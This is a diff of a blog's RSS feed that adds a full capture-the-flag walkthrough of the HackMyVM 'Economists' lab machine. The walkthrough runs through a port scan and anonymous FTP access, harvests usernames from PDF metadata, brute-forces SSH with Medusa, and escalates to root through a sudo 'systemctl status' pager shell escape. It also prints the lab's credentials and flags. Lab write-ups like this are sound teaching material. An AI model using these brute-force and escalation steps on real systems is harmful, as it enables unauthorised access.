@@ -1,46 +1,121 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Systemctl on Null Blog</title>
     <link>https://nvru.github.io/tags/systemctl/</link>
     <description>Recent content in Systemctl on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Fri, 17 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/systemctl/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Fri, 17 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/systemctl/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Economists - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/economists/</link>
       <pubDate>Fri, 17 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/economists/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.26&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by brute-forcing SSH credentials obtained during enumeration, and escalate privileges by abusing a misconfigured &lt;code&gt;sudo&lt;/code&gt; rule allowing execution of &lt;code&gt;systemctl&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/economists/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.26 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;results&#34;&gt;Results&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     vsftpd 3.0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Brochure-1.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Brochure-2.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Financial-infographics-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Gameboard-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Growth-timeline.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Population-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.41
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The target exposed three services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Economists machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.26</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by brute-forcing SSH credentials obtained during enumeration, and escalate privileges by abusing a misconfigured <code>sudo</code> rule allowing execution of <code>systemctl</code>.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/economists/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.26 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h2 id="results">Results</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     vsftpd 3.0.3
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Brochure-1.pdf
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Brochure-2.pdf
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Financial-infographics-poster.pdf
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Gameboard-poster.pdf
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Growth-timeline.pdf
+</span></span><span style="display:flex;"><span>| -rw-rw-r--    Population-poster.pdf
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.41
+</span></span></code></pre></div><p>The target exposed three services:</p>
+<ul>
+<li>FTP (anonymous access enabled)</li>
+<li>SSH</li>
+<li>Apache HTTP server</li>
+</ul>
+<p>Anonymous FTP immediately stood out as the most promising attack surface.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="ftp">FTP</h2>
+<p>Nmap revealed that anonymous authentication was enabled on the FTP service.</p>
+<p>After logging in as <code>anonymous</code>, I downloaded all available PDF files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>anonymous
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mget ./*
+</span></span></code></pre></div><p><img alt="FTP PDFs" loading="lazy" src="/images/hmv/economists/ftp_pdfs.png"></p>
+<p>Since the files looked like company documents, I inspected their metadata.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>exiftool * | grep -i autho | cut -d <span style="color:#e6db74">&#34;:&#34;</span> -f2 | uniq &gt; ../../creds/users
+</span></span></code></pre></div><p>The metadata revealed several author names which were likely employee usernames.</p>
+<p><img alt="PDF authors" loading="lazy" src="/images/hmv/economists/exif_author.png"></p>
+<p>Because SSH was available, these usernames would later become useful for password attacks.</p>
+<hr>
+<h2 id="web-enumeration">Web Enumeration</h2>
+<p>Browsing the website did not immediately reveal anything interesting.</p>
+<p>One useful piece of information was the company email address:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>info@elite-economists.hmv
+</span></span></code></pre></div><p>This suggested the virtual host:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>elite-economists.hmv
+</span></span></code></pre></div><p>After adding it to <code>/etc/hosts</code>, I continued enumerating the website.</p>
+<p><img alt="Email address" loading="lazy" src="/images/hmv/economists/email.png"></p>
+<p><img alt="Hosts entry" loading="lazy" src="/images/hmv/economists/hosts.png"></p>
+<p>Neither directory brute forcing nor Nikto revealed anything useful, so I shifted my focus back to SSH.</p>
+<hr>
+<h2 id="ssh-password-attack">SSH Password Attack</h2>
+<p>Using the usernames recovered from the PDF metadata, I attempted password brute forcing.</p>
+<p><img alt="Hydra" loading="lazy" src="/images/hmv/economists/hydra.png"></p>
+<p>RockYou did not produce any valid credentials, so I generated a custom wordlist using CeWL and used Medusa against SSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>medusa -M ssh <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-h 10.10.10.26 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-U creds/users <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-P misc/cewl_passwd
+</span></span></code></pre></div><p>A valid credential pair was recovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>joesph : wealthiest
+</span></span></code></pre></div><p><img alt="Medusa" loading="lazy" src="/images/hmv/economists/medusa.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials, I successfully logged in through SSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: joesph
+</span></span><span style="display:flex;"><span>Password: wealthiest
+</span></span></code></pre></div><p><img alt="SSH Login" loading="lazy" src="/images/hmv/economists/ssh_joseph.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="joesph--root">joesph → root</h2>
+<p>The first step after obtaining a shell was checking the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>joesph</code> could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/systemctl status
+</span></span></code></pre></div><p>as <strong>any user</strong>, including <strong>root</strong>, without providing a password.</p>
+<p><img alt="Sudo permissions" loading="lazy" src="/images/hmv/economists/sudo_perm.png"></p>
+<p>The <code>systemctl status</code> command displays its output through the <code>less</code> pager by default.</p>
+<p>This is important because <code>less</code> allows spawning an interactive shell using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>!/bin/bash
+</span></span></code></pre></div><p>I started the allowed command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/systemctl status
+</span></span></code></pre></div><p>Once inside the pager, I executed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>!/bin/bash
+</span></span></code></pre></div><p>This immediately spawned a root shell.</p>
+<p><img alt="Less escape" loading="lazy" src="/images/hmv/economists/less.png"></p>
+<p>Verifying the current user confirmed successful privilege escalation to root</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/economists/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>joesph:wealthiest
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{37q3p33CsMJgJQbrbYZMUFfTu}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{NwER6XWyM8p5VpeFEkkcGYyeJ}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
